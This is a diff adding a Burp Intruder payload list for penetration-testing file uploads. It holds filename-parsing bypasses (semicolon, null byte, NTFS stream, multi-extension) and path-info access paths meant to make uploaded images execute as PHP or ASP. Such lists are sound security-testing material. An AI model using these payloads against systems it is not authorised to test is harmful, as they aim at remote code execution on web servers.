@@ -1,0 +1,57 @@
+# --- Upload filenames (Intruder: filename position) ---
+# IIS 6 semicolon parsing: file.asp;file.jpg executes as file.asp
+test.asp;test.jpg
+test.asp;.jpg
+test.aspx;test.jpg
+test.asa;test.jpg
+test.cer;test.jpg
+test.cdx;test.jpg
+test.php;test.jpg
+test.jsp;test.jpg
+# IIS 6 directory parsing: anything inside a folder named *.asp executes
+test.asp/test.jpg
+test.asp\test.jpg
+# Trailing dot / space / NTFS stream (Windows strips these)
+test.asp.
+test.asp...
+test.asp%20
+test.asp%20%20
+test.asp::$DATA
+test.aspx::$DATA
+test.php::$DATA
+test.php::$DATA.jpg
+test.asp::$INDEX_ALLOCATION
+# Null byte (WSTG: .asp%00.jpg, 1.jpg%00.php)
+test.asp%00.jpg
+test.aspx%00.jpg
+test.php%00.jpg
+test.jsp%00.jpg
+1.jpg%00.php
+1.jpg%00.asp
+1.jpg\x00.php
+# Semicolon without image part (WSTG .php;jpg)
+test.php;jpg
+test.asp;jpg
+test.jsp;jpg
+# Apache multi-extension (AddHandler matches anywhere)
+test.php.xxx
+test.php.unknown
+test.php.jpg
+test.php5.jpg
+test.phtml.jpg
+# Tomcat / Java path params
+test.jsp;.jpg
+test.jsp%00
+test.jsp/
+test.jsp%20
+# --- Post-upload ACCESS paths (Intruder on the GET request, after uploading test.jpg containing the PHP marker) ---
+# Nginx + PHP-FPM cgi.fix_pathinfo: /uploads/test.jpg/x.php executes test.jpg as PHP
+/UPLOAD_DIR/test.jpg/x.php
+/UPLOAD_DIR/test.jpg/.php
+/UPLOAD_DIR/test.jpg%00.php
+/UPLOAD_DIR/test.jpg/test.php
+/UPLOAD_DIR/test.gif/x.php
+/UPLOAD_DIR/test.png/x.php
+# IIS 7 / FastCGI same pathinfo issue
+/UPLOAD_DIR/test.jpg/x.aspx
+/UPLOAD_DIR/test.jpg/x.php
